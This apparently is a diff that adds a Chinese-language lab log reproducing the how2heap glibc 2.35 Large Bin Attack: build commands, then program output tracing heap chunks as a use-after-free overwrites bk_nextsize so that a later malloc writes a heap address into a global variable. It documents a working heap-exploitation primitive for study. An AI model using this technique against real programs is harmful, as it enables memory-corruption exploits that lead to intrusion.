@@ -1,0 +1,78 @@
+################ 复现 A：how2heap glibc 2.35 Large Bin Attack ################
+
+### 0. 环境
+$ bash -c ldd --version | head -1
+ldd (Ubuntu GLIBC 2.35-0ubuntu3.15) 2.35
+$ bash -c gcc --version | head -1
+gcc (Ubuntu 11.4.0-1ubuntu1~22.04.3) 11.4.0
+
+### 1. 编译（-g -O0，便于 gdb 观察）
+$ make clean
+rm -f large_bin_attack large_bin_attack_mitigation unsorted_bin_attack_blocked
+$ make
+gcc -g -O0 -Wall -Wextra -Wno-unused-result -o large_bin_attack large_bin_attack.c
+gcc -g -O0 -Wall -Wextra -Wno-unused-result -o large_bin_attack_mitigation large_bin_attack_mitigation.c
+gcc -g -O0 -Wall -Wextra -Wno-unused-result -o unsorted_bin_attack_blocked unsorted_bin_attack_blocked.c
+
+### 2. 运行 PoC
+$ ./large_bin_attack
+=====================================================================
+ glibc 2.35 Large Bin Attack PoC（改编自 how2heap glibc_2.35）
+=====================================================================
+
+[*] 攻击目标：target 全局变量
+    &target = 0x5ea3baf5a050, 初始值 = 0x0 (0)
+
+[*] 关键 size 说明：
+    malloc(0x428) -> chunk 0x430，malloc(0x418) -> chunk 0x420
+    二者都 >= 0x400（large bin 下界）且 > tcache 上限 0x410，
+    因此 free 后只会进 unsorted bin，不会进 tcache。
+
+[1] p1 = malloc(0x428)
+[1] guard1 = malloc(0x18)   /* 防止 free(p1) 时与相邻 chunk 合并 */
+[2] p2 = malloc(0x418)      /* 比 p1 小，但属于同一个 large bin（索引 64） */
+[2] guard2 = malloc(0x18)   /* 防止 free(p2) 时与 top chunk 合并 */
+
+[*] 初始堆布局：
+    p1   user=0x5ea3e7ea82a0 chunk=0x5ea3e7ea8290 prev_size=0x0 size=0x431 fd=(nil) bk=(nil) fd_nextsize=(nil) bk_nextsize=(nil)
+    p2   user=0x5ea3e7ea86f0 chunk=0x5ea3e7ea86e0 prev_size=0x0 size=0x421 fd=(nil) bk=(nil) fd_nextsize=(nil) bk_nextsize=(nil)
+
+[3] free(p1)   /* p1(0x430) 进入 unsorted bin */
+[*] free(p1) 之后：
+    p1   user=0x5ea3e7ea82a0 chunk=0x5ea3e7ea8290 prev_size=0x0 size=0x431 fd=0x758f71e1ace0 bk=0x758f71e1ace0 fd_nextsize=(nil) bk_nextsize=(nil)
+
+[4] g3 = malloc(0x438)   /* 请求 0x440，比 p1 大，无法从 p1 切分；
+                          unsorted bin 整理时把 p1 挂入 large bin(64) */
+    g3 = 0x5ea3e7ea8b30
+[*] p1 进入 large bin 之后（fd/bk 指向 bin head，位于 libc；
+    fd_nextsize/bk_nextsize 在只有它一个 chunk 时指向自己）：
+    p1   user=0x5ea3e7ea82a0 chunk=0x5ea3e7ea8290 prev_size=0x0 size=0x431 fd=0x758f71e1b0d0 bk=0x758f71e1b0d0 fd_nextsize=0x5ea3e7ea8290 bk_nextsize=0x5ea3e7ea8290
+
+[5] free(p2)   /* p2(0x420) 进入 unsorted bin，等待下一次 malloc 时被整理 */
+[*] free(p2) 之后：
+    p2   user=0x5ea3e7ea86f0 chunk=0x5ea3e7ea86e0 prev_size=0x0 size=0x421 fd=0x758f71e1ace0 bk=0x758f71e1ace0 fd_nextsize=(nil) bk_nextsize=(nil)
+[*] 此时 large bin(64) 中有 p1(0x430)，unsorted bin 中有 p2(0x420)
+
+[6] 漏洞点：p1 已经被 free，但仍可通过 UAF 写其数据区。
+    p1[3] 即 p1->bk_nextsize（chunk 偏移 0x28），改写为 &target - 0x20；
+    p1[3] 等价于 p1->bk_nextsize。
+    p1[3] = 0x5ea3baf5a030 = &target - 0x20
+[*] 篡改后：
+    p1   user=0x5ea3e7ea82a0 chunk=0x5ea3e7ea8290 prev_size=0x0 size=0x431 fd=0x758f71e1b0d0 bk=0x758f71e1b0d0 fd_nextsize=0x5ea3e7ea8290 bk_nextsize=0x5ea3baf5a030
+
+[7] g4 = malloc(0x438)   /* 再次整理 unsorted bin：
+                          p2(0x420) 进入 large bin(64)。由于 0x420 < 0x430，
+                          走 "smallest" 分支：victim->bk_nextsize->fd_nextsize = victim
+                          即 *(bk_nextsize + 0x20) = *(target) = p2 chunk 地址 */
+    g4 = 0x5ea3e7ea8f70（从 top chunk 分配，不经过 p2）
+[*] 攻击后：
+    p1   user=0x5ea3e7ea82a0 chunk=0x5ea3e7ea8290 prev_size=0x0 size=0x431 fd=0x5ea3e7ea86e0 bk=0x758f71e1b0d0 fd_nextsize=0x5ea3e7ea8290 bk_nextsize=0x5ea3e7ea86e0
+    p2   user=0x5ea3e7ea86f0 chunk=0x5ea3e7ea86e0 prev_size=0x0 size=0x421 fd=0x758f71e1b0d0 bk=0x5ea3e7ea8290 fd_nextsize=0x5ea3e7ea8290 bk_nextsize=0x5ea3baf5a030
+
+[8] 结果验证：
+    &target = 0x5ea3baf5a050, target = 0x5ea3e7ea86e0 (104058063587040) = 0x5ea3e7ea86e0
+    p2 chunk = 0x5ea3e7ea86e0
+[+] 断言通过：target 已被覆盖为 p2 的 chunk 地址（一个很大的堆地址）
+[+] Large Bin Attack（glibc 2.35，smallest 分支）复现成功！
+
+[exit code: 0]
